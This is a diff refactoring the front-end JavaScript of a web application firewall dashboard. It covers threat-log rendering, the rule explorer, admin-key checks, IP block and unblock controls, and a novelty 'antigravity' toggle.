     }, 15000);
   }
 }
 
-function logThreatStreamSystemMessage(status, message, isError = false) {
-  const tbody = document.getElementById("soc-threat-logs-body");
-  if (!tbody) return;
-
+function showStreamStatus(status, message, isError = false) {
+  const tbody = byId("soc-threat-logs-body");
   // Only the latest connection state is useful
-  tbody.querySelectorAll(".sys-msg-row").forEach(r => r.remove());
-
-  const row = document.createElement("tr");
-  row.className = "sys-msg-row";
-  row.innerHTML = `
-    <td colspan="5" style="text-align: center; color: ${isError ? 'var(--color-orange)' : 'var(--color-green)'}; font-style: italic; background-color: var(--gray-950);">
-      [${status}] — ${message}
-    </td>
-  `;
-  tbody.prepend(row);
+  tbody.querySelectorAll(".sys-msg-row").forEach((row) => row.remove());
+  tbody.prepend(make("tr", { className: "sys-msg-row" }, [
+    make("td", { colspan: "5", className: isError ? "text-orange" : "text-green", text: `[${status}] — ${message}` })
+  ]));
 }
 
-function appendLiveThreatLog(threat) {
-  const tbody = document.getElementById("soc-threat-logs-body");
-  if (!tbody) return;
-
-  // Remove empty placeholder row if present
-  const placeholder = document.getElementById("soc-empty-row");
+function appendThreatRow(threat) {
+  const tbody = byId("soc-threat-logs-body");
+  const placeholder = byId("soc-empty-row");
   if (placeholder) placeholder.remove();
 
-  const tr = document.createElement("tr");
+  const row = make("tr", {}, [
+    make("td", { className: "soc-time", text: formatUtc(threat.timestamp) }),
+    make("td", {}, [make("span", { className: `badge ${levelBadge(threat.threat_level)}`, text: threat.threat_level })]),
+    make("td", { className: "text-blue soc-rule", text: threat.rule_id }),
+    make("td", { text: threat.rule_name, title: `${threat.method} ${threat.path}` }),
+    make("td", { className: "soc-ip", text: threat.client_ip })
+  ]);
+  tbody.prepend(row);
 
-  const timeStr = formatISOTime(threat.timestamp);
-  const severity = threat.threat_level;
-  const ruleId = threat.rule_id;
-  const ruleName = threat.rule_name;
-  const ip = threat.client_ip;
-
-  tr.innerHTML = `
-    <td style="color:var(--gray-400); white-space:nowrap;">${timeStr}</td>
-    <td><span class="badge ${getLevelBadgeClass(severity)}">${severity}</span></td>
-    <td class="text-blue" style="font-weight:600;">${escapeHtml(ruleId)}</td>
-    <td>${escapeHtml(ruleName)}</td>
-    <td style="color:var(--gray-400); text-align:right;">${escapeHtml(ip)}</td>
-  `;
-
-  tbody.prepend(tr);
-
-  // Smooth slide-in transition
   if (canAnimate()) {
-    gsap.fromTo(tr,
+    gsap.fromTo(row,
       { opacity: 0, x: -10 },
       { opacity: 1, x: 0, duration: 0.35, ease: "power2.out" }
     );
   }
 
   // Keep log size bounded (max 50 rows in DOM)
-  while (tbody.children.length > 50) {
-    tbody.lastElementChild.remove();
-  }
+  while (tbody.children.length > 50) tbody.lastElementChild.remove();
 }
 
-function formatISOTime(isoString) {
-  try {
-    const d = new Date(isoString);
-    const pad = (n) => String(n).padStart(2, '0');
-    return `${d.getUTCFullYear()}-${pad(d.getUTCMonth()+1)}-${pad(d.getUTCDate())} ${pad(d.getUTCHours())}:${pad(d.getUTCMinutes())}:${pad(d.getUTCSeconds())}`;
-  } catch (e) {
-    return '00:00:00';
-  }
+function formatUtc(isoString) {
+  return new Date(isoString).toISOString().slice(0, 19).replace("T", " ");
 }
 
-// ── 7. RULE INTELLIGENCE EXPLORER ──────────────────────────────────
+function levelBadge(level) {
+  return ["critical", "high", "medium", "low"].includes(level) ? `badge-${level}` : "badge-neutral";
+}
+
+// ── 6. RULE INTELLIGENCE EXPLORER ────────────────────────────────────
+let allRules = [];
+
+/** Call an admin endpoint with the stored key. A rejected key is removed. */
+async function adminRequest(path) {
+  const { status, data } = await api.json(path, { admin: true });
+  if (status === 401) auth.set(null);
+  if (status !== 200) throw new Error(typeof data.detail === "string" ? data.detail : `HTTP ${status}`);
+  return data;
+}
+
+function showRulesMessage(text) {
+  byId("rules-explorer-tbody").replaceChildren(make("tr", {}, [
+    make("td", { colspan: "4", className: "rules-message", text })
+  ]));
+}
+
 async function initRuleExplorer() {
-  const key = localStorage.getItem('waf_admin_key');
-  if (!key) {
-    renderRulesPlaceholder("[Admin authorization token is required to view signature assets. Enter token below.]");
+  if (!auth.key) {
+    allRules = [];
+    showRulesMessage("[Admin authorization token is required to view signature assets. Enter token in the workspace below.]");
     return;
   }
-
-  renderRulesPlaceholder("Syncing rule signatures from WAF storage...");
-  
+  showRulesMessage("Syncing rule signatures from WAF storage...");
   try {
-    const data = await WAF_API.request('admin/rules');
-    WAF_STATE.allRules = data.rules || [];
-    WAF_STATE.filteredRules = [...WAF_STATE.allRules];
-    renderRulesTableData();
+    allRules = (await adminRequest("/api/admin/rules")).rules;
+    filterRulesExplorer();
   } catch (err) {
-    renderRulesPlaceholder(`[SYNC ERROR] Failed to fetch signatures: ${err.message}`);
+    if (auth.key) showRulesMessage(`[SYNC ERROR] Failed to fetch signatures: ${err.message}`);
   }
-}
-
-function renderRulesPlaceholder(msg) {
-  const container = document.getElementById("rules-explorer-tbody");
-  if (!container) return;
-  container.innerHTML = `<tr><td colspan="4" style="text-align:center; padding:var(--space-8); color:var(--gray-400);">${msg}</td></tr>`;
-}
-
-function renderRulesTableData() {
-  const tbody = document.getElementById("rules-explorer-tbody");
-  if (!tbody) return;
-
-  if (WAF_STATE.filteredRules.length === 0) {
-    tbody.innerHTML = `<tr><td colspan="4" style="text-align:center; padding:var(--space-6); color:var(--gray-400);">No rule signatures matched the active search filters.</td></tr>`;
-    return;
-  }
-
-  tbody.innerHTML = "";
-  WAF_STATE.filteredRules.forEach(rule => {
-    const tr = document.createElement("tr");
-    tr.innerHTML = `
-      <td class="text-blue" style="font-weight:600; width:130px;">${escapeHtml(rule.id)}</td>
-      <td style="font-weight:500;">${escapeHtml(rule.name)}</td>
-      <td style="width:120px;"><span class="badge ${getLevelBadgeClass(rule.threat_level)}">${escapeHtml(rule.threat_level)}</span></td>
-      <td class="rule-pattern-col" title="${escapeHtml(rule.pattern)}">${escapeHtml(rule.pattern)}</td>
-    `;
-    tbody.appendChild(tr);
-  });
 }
 
 function filterRulesExplorer() {
-  const searchQuery = document.getElementById("rules-search-field").value.toLowerCase().trim();
-  const severityFilter = document.getElementById("rules-filter-severity").value;
+  if (!allRules.length) return;
+  const query = byId("rules-search-field").value.toLowerCase().trim();
+  const severity = byId("rules-filter-severity").value;
+  const matches = allRules.filter((rule) =>
+    [rule.id, rule.name, rule.pattern].some((text) => text.toLowerCase().includes(query))
+    && (severity === "all" || rule.threat_level === severity));
 
-  WAF_STATE.filteredRules = WAF_STATE.allRules.filter(rule => {
-    const matchesSearch = rule.id.toLowerCase().includes(searchQuery) || 
-                          rule.name.toLowerCase().includes(searchQuery) ||
-                          rule.pattern.toLowerCase().includes(searchQuery);
-
-    const matchesSeverity = (severityFilter === "all") || (rule.threat_level.toLowerCase() === severityFilter);
-
-    return matchesSearch && matchesSeverity;
-  });
-
-  renderRulesTableData();
+  if (!matches.length) {
+    showRulesMessage("No rule signatures matched the active search filters.");
+    return;
+  }
+  byId("rules-explorer-tbody").replaceChildren(...matches.map((rule) => make("tr", {}, [
+    make("td", { className: "text-blue rule-id-col", text: rule.id }),
+    make("td", { text: rule.name }),
+    make("td", {}, [make("span", { className: `badge ${levelBadge(rule.threat_level)}`, text: rule.threat_level })]),
+    make("td", { className: "rule-pattern-col", title: rule.pattern, text: rule.pattern })
+  ])));
 }
 
-// ── 8. ADMINISTRATIVE CONTROLS ─────────────────────────────────────
-const adminTrigger = document.getElementById("admin-workspace-trigger");
-const adminBody = document.getElementById("admin-workspace-body");
-
+// ── 7. ADMINISTRATIVE CONTROLS ───────────────────────────────────────
 function toggleAdminWorkspace() {
-  const active = adminTrigger.classList.toggle("active");
-  adminTrigger.setAttribute("aria-expanded", String(active));
-  adminTrigger.querySelector("#admin-expand-indicator").textContent = active ? "Collapse ▲" : "Expand ▼";
-  adminBody.classList.toggle("active", active);
-  
-  if (active) {
-    syncAdminState();
-  }
+  const trigger = byId("admin-workspace-trigger");
+  const active = trigger.classList.toggle("active");
+  trigger.setAttribute("aria-expanded", String(active));
+  byId("admin-expand-indicator").textContent = active ? "Collapse ▲" : "Expand ▼";
+  byId("admin-workspace-body").classList.toggle("active", active);
 }
 
 function toggleAdminKeyVisibility() {
-  const keyField = document.getElementById("admin-key-field");
-  const btn = document.getElementById("btn-toggle-key-visible");
-  const isPass = keyField.type === "password";
-  keyField.type = isPass ? "text" : "password";
-  btn.textContent = isPass ? "Hide" : "Show";
+  const field = byId("admin-key-field");
+  const hidden = field.type === "password";
+  field.type = hidden ? "text" : "password";
+  byId("btn-toggle-key-visible").textContent = hidden ? "Hide" : "Show";
 }
 
-function saveAdminKey() {
-  const keyField = document.getElementById("admin-key-field");
-  const key = keyField.value.trim();
-  
-  if (key) {
-    localStorage.setItem('waf_admin_key', key);
-    logAdminOutput("WAF Admin token set. Checking credential authorization...");
-  } else {
-    localStorage.removeItem('waf_admin_key');
-    logAdminOutput("WAF Admin token cleared.");
+function setKeyStatus(text, className) {
+  const status = byId("admin-key-status");
+  status.textContent = text;
+  status.className = `admin-status-text ${className}`;
+}
+
+async function saveAdminKey() {
+  const key = byId("admin-key-field").value.trim();
+  if (!key) {
+    auth.set(null);
+    return;
+  }
+  setKeyStatus("Checking the key...", "");
+  try {
+    const { status, data } = await api.json("/api/admin/stats", { headers: { "X-Admin-Key": key } });
+    if (status === 200) auth.set(key);
+    else setKeyStatus(typeof data.detail === "string" ? data.detail : `The server answered HTTP ${status}.`, "text-red");
+  } catch (err) {
+    setKeyStatus("The key could not be checked.", "text-red");
+  }
+}
+
+function syncAdminState() {
+  const unlocked = Boolean(auth.key);
+  byId("admin-key-field").value = auth.key || "";
+  byId("admin-ops-controls").inert = !unlocked;
+  if (unlocked) setKeyStatus("✓ Authentication token loaded from storage.", "text-green");
+  else setKeyStatus("No credentials loaded. Features require X-Admin-Key configuration.", "text-orange");
+  initRuleExplorer();
+  refreshBlocklistTable();
+}
+
+async function refreshBlocklistTable() {
+  let ips = [];
+  let message = "No active perimeter address blocks.";
+  if (auth.key) {
+    try {
+      ips = (await adminRequest("/api/admin/blocklist")).blocked_ips;
+    } catch (err) {
+      message = `Blocklist could not be loaded: ${err.message}`;
+    }
+  }
+  byId("admin-blocklist-tbody").replaceChildren(...(ips.length ? ips.map((ip) => {
+    const button = make("button", { type: "button", className: "btn btn-danger btn-small", text: "Unblock", "aria-label": `Unblock ${ip}` });
+    button.addEventListener("click", () => terminals.admin.run(`waf unblock ${shellQuote(ip)}`));
+    return make("tr", {}, [
+      make("td", { text: ip }),
+      make("td", { text: "Manual Firewall Ban" }),
+      make("td", { style: "text-align: right;" }, [button])
+    ]);
+  }) : [make("tr", {}, [make("td", { colspan: "3", className: "table-message", text: message })])]));
+}
+
+/** Quote a form value so that the terminal reads it as one plain argument. */
+function shellQuote(text) {
+  return /^[\w.:-]+$/.test(text) ? text : `'${text.replace(/'/g, "'\\''")}'`;
+}
+
+function blockIPAddress() {
+  const ipField = byId("admin-block-ip-addr");
+  const reasonField = byId("admin-block-ip-reason");
+  const ip = ipField.value.trim();
+  if (!ip) {
+    ipField.focus();
+    return;
+  }
+  const reason = reasonField.value.trim();
+  terminals.admin.run(`waf block ${shellQuote(ip)}${reason ? ` ${shellQuote(reason)}` : ""}`);
+  ipField.value = "";
+  reasonField.value = "";
+}
+
+function initAdmin() {
+  auth.addEventListener("change", syncAdminState);
+  live.addEventListener("blocklist", refreshBlocklistTable);
+  for (const button of document.querySelectorAll("[data-admin-command]")) {
+    button.addEventListener("click", () => terminals.admin.run(button.dataset.adminCommand));
   }
   syncAdminState();
 }
 
-function syncAdminState() {
-  const key = localStorage.getItem('waf_admin_key');
-  const keyField = document.getElementById("admin-key-field");
-  const keyStatus = document.getElementById("admin-key-status");
-  const opsControls = document.getElementById("admin-ops-controls");
+// ── 8. ANTIGRAVITY CONTROLLER ────────────────────────────────────────
+async function toggleGravityState() {
+  const gravity = byId("sb-gravity-val");
+  const log = (text) => terminals.admin.print(text, "term-dim");
 
-  if (key) {
-    keyField.value = key;
-    keyStatus.textContent = "✓ Authentication token loaded from storage.";
-    keyStatus.className = "admin-status-text text-green";
-    opsControls.style.opacity = "1";
-    opsControls.style.pointerEvents = "auto";
-    WAF_STATE.adminKeyConfigured = true;
-    
-    // Sync related views
-    initRuleExplorer();
-    fetchAdminStats();
-    fetchAdminBlocklist();
-  } else {
-    keyField.value = "";
-    keyStatus.textContent = "No credentials loaded. Features require X-Admin-Key configuration.";
-    keyStatus.className = "admin-status-text text-orange";
-    opsControls.style.opacity = "0.4";
-    opsControls.style.pointerEvents = "none";
-    WAF_STATE.adminKeyConfigured = false;
-    
-    // Revert rule view to lock message
-    renderRulesPlaceholder("[Admin authorization token is required to view signature assets. Enter token below.]");
-  }
-}
-
-function logAdminOutput(text) {
-  const output = document.getElementById("admin-output-console");
-  if (!output) return;
-  output.textContent = `$ ${text}\n` + output.textContent;
-}
-
-async function fetchAdminStats() {
-  logAdminOutput("waf admin stats --detailed");
-  try {
-    const data = await WAF_API.request('admin/stats');
-    logAdminOutput("WAF System Stats details:\n" + JSON.stringify(data, null, 2));
-  } catch (err) {
-    logAdminOutput(`[ERROR] Stats sync failed: ${err.message}`);
-  }
-}
-
-async function fetchAdminBlocklist() {
-  logAdminOutput("waf blocklist show");
-  try {
-    const data = await WAF_API.request('admin/blocklist');
-    logAdminOutput(`Banned assets: ${data.count} addresses active.`);
-    renderAdminBlocklistTable(data.blocked_ips);
-  } catch (err) {
-    logAdminOutput(`[ERROR] Blocklist fetch failed: ${err.message}`);
-  }
-}
-
-async function blockIPAddress() {
-  const ipField = document.getElementById("admin-block-ip-addr");
-  const reasonField = document.getElementById("admin-block-ip-reason");
-  const ip = ipField.value.trim();
-  const reason = reasonField.value.trim() || "Manual Administrator Ban";
-
-  if (!ip) return;
-
-  logAdminOutput(`waf blocklist add ${ip}`);
-  try {
-    const data = await WAF_API.request('admin/blocklist', {
-      method: 'POST',
-      body: JSON.stringify({ ip, reason })
-    });
-    logAdminOutput(`Successfully blocked ${ip}. Reason: ${reason}`);
-    ipField.value = "";
-    reasonField.value = "";
-    fetchAdminBlocklist();
-    syncStatsData();
-  } catch (err) {
-    logAdminOutput(`[ERROR] Ban target failed: ${err.message}`);
-  }
-}
-
-async function unblockIPAddress(ip) {
-  logAdminOutput(`waf blocklist remove ${ip}`);
-  try {
-    await WAF_API.request(`admin/blocklist/${ip}`, {
-      method: 'DELETE'
-    });
-    logAdminOutput(`Banned rule for ${ip} deleted.`);
-    fetchAdminBlocklist();
-    syncStatsData();
-  } catch (err) {
-    logAdminOutput(`[ERROR] Unban target failed: ${err.message}`);
-  }
-}
-
-function renderAdminBlocklistTable(ips) {
-  const tbody = document.getElementById("admin-blocklist-tbody");
-  if (!tbody) return;
-
-  if (!ips || ips.length === 0) {
-    tbody.innerHTML = `<tr><td colspan="3" style="text-align: center; color: var(--gray-500);">No active perimeter address blocks.</td></tr>`;
+  if (document.body.classList.contains("zero-gravity")) {
+    document.body.classList.remove("zero-gravity");
+    gravity.textContent = "9.8 m/s²";
+    gravity.className = "";
+    log("waf gravity --enable\nGravity restored to Earth Standard (9.80665 m/s²).\n");
     return;
   }
 
-  tbody.innerHTML = "";
-  ips.forEach(ip => {
-    const tr = document.createElement("tr");
-    tr.innerHTML = `
-      <td>${escapeHtml(ip)}</td>
-      <td>Manual Firewall Ban</td>
-      <td style="text-align: right;">
-        <button class="btn btn-danger" style="padding:2px 8px; font-size:0.6875rem;" onclick="unblockIPAddress('${escapeHtml(ip)}')">Unblock</button>
-      </td>
-    `;
-    tbody.appendChild(tr);
-  });
+  log("waf gravity --disable\nRequesting physics override signature...\n");
+  try {
+    const { data } = await api.json("/api/gravity?code=1807", { headers: { "X-Antigravity": "true" } });
+    if (data.status !== "disabled 🚀") return;
+    document.body.classList.add("zero-gravity");
+    gravity.textContent = "ZERO-G 🚀";
+    gravity.className = "text-green";
+    log(`[SUCCESS] Antigravity activated.\nMessage: "${data.message}"\nReference: ${data.reference}\n`);
+  } catch (err) {
+    log(`[ERROR] Antigravity authorization failed: ${err.message}\n`);
+  }
 }
 
-// ── 9. UTILITY METHODS ────────────────────────────────────────────────
-function escapeHtml(text) {
-  if (!text) return '';
-  return text.toString()
-    .replace(/&/g, "&amp;")
-    .replace(/</g, "&lt;")
-    .replace(/>/g, "&gt;")
-    .replace(/"/g, "&quot;")
-    .replace(/'/g, "&#039;");
-}
-
-function getLevelBadgeClass(lvl) {
-  const l = lvl ? lvl.toLowerCase() : '';
-  if (l === 'critical') return 'badge-critical';
-  if (l === 'high') return 'badge-high';
-  if (l === 'medium') return 'badge-medium';
-  if (l === 'low' || l === 'info' || l === 'informational') return 'badge-low';
-  return 'badge-ok';
-}
-
-function initDashboardAnimations() {
-  if (!canAnimate() || !window.ScrollTrigger) return;
-  gsap.registerPlugin(ScrollTrigger);
-
-  // Fade and slide in layout elements as they enter viewport
-  gsap.utils.toArray('[data-reveal]').forEach(el => {
-    gsap.fromTo(el, 
-      { opacity: 0, y: 16 },
-      {
-        opacity: 1,
-        y: 0,
-        duration: 0.6,
-        ease: "power2.out",
-        scrollTrigger: {
-          trigger: el,
-          start: "top 90%",
-          once: true
-        }
-      }
-    );
-  });
-}
-
-// ── 10. SETUP & INITIALIZATION ───────────────────────────────────────
+// ── 9. SETUP ─────────────────────────────────────────────────────────
 function initMobileMenu() {
-  const button = document.getElementById("menu-toggle-btn");
-  const overlay = document.getElementById("mobile-nav-overlay");
+  const button = byId("menu-toggle-btn");
+  const overlay = byId("mobile-nav-overlay");
   const setOpen = (open) => {
     overlay.classList.toggle("active", open);
     button.setAttribute("aria-expanded", String(open));
@@ -969,89 +603,19 @@ function initMobileMenu() {
   });
 }
 
-window.addEventListener("DOMContentLoaded", () => {
-  // Start Boot Sequence
-  initBootScreen();
-  initDashboardAnimations();
-  runStartupChecks();
-  startMetricSyncTimer();
-  initMobileMenu();
-
-  // Set up UTC clock refresh
-  setInterval(() => {
-    const clock = document.getElementById("sb-time");
-    if (clock) {
-      const now = new Date();
-      const h = String(now.getUTCHours()).padStart(2, '0');
-      const m = String(now.getUTCMinutes()).padStart(2, '0');
-      const s = String(now.getUTCSeconds()).padStart(2, '0');
-      clock.textContent = `${h}:${m}:${s} UTC`;
-    }
-  }, 1000);
-
-  // Initialize UI forms and keys
-  updateAdminKeyState();
-  
-  // Setup Textarea resizing
-  const inputEl = document.getElementById("sandbox-input");
-  if (inputEl) {
-    inputEl.addEventListener("input", () => {
-      autoResizeTextarea(inputEl);
-      updateCharCount(inputEl);
-    });
-    // Set initial size
-    autoResizeTextarea(inputEl);
-    updateCharCount(inputEl);
-  }
-});
-
-function updateAdminKeyState() {
-  const key = localStorage.getItem('waf_admin_key');
-  const keyField = document.getElementById("admin-key-field");
-  if (keyField && key) {
-    keyField.value = key;
-  }
-  syncAdminState();
+function initClock() {
+  const tick = () => { byId("sb-time").textContent = `${new Date().toISOString().slice(11, 19)} UTC`; };
+  tick();
+  setInterval(tick, 1000);
 }
 
-// ── 11. ANTIGRAVITY CONTROLLER ───────────────────────────────────────
-async function toggleGravityState() {
-  const body = document.body;
-  const isZeroG = body.classList.contains("zero-gravity");
-  
-  if (isZeroG) {
-    body.classList.remove("zero-gravity");
-    const gravVal = document.getElementById("sb-gravity-val");
-    if (gravVal) {
-      gravVal.textContent = "9.8 m/s²";
-      gravVal.className = "";
-    }
-    logAdminOutput("waf gravity --enable\nGravity restored to Earth Standard (9.80665 m/s²).");
-  } else {
-    logAdminOutput("waf gravity --disable\nRequesting physics override signature...");
-    try {
-      const data = await fetch('/api/gravity?code=1807', {
-        headers: {
-          'X-Antigravity': 'true',
-          'X-Requested-With': 'XMLHttpRequest'
-        }
-      }).then(res => res.json());
-
-      if (data.status === "disabled 🚀") {
-        body.classList.add("zero-gravity");
-        const gravVal = document.getElementById("sb-gravity-val");
-        if (gravVal) {
-          gravVal.textContent = "ZERO-G 🚀";
-          gravVal.className = "text-green";
-        }
-        logAdminOutput(`waf gravity --disable\n[SUCCESS] Antigravity activated.\nMessage: "${data.message}"\nReference: ${data.reference}`);
-      }
-    } catch (err) {
-      logAdminOutput(`[ERROR] Antigravity authorization failed: ${err.message}`);
-    }
-  }
-}
-
-// Expose toggleGravityState to the HTML markup context
-window.toggleGravityState = toggleGravityState;
-
+// Deferred script: the document is parsed
+initBootScreen();
+initMobileMenu();
+initClock();
+initMetrics();
+initTerminals();
+initSandbox();
+initAdmin();
+initDashboardAnimations();
+runStartupChecks();
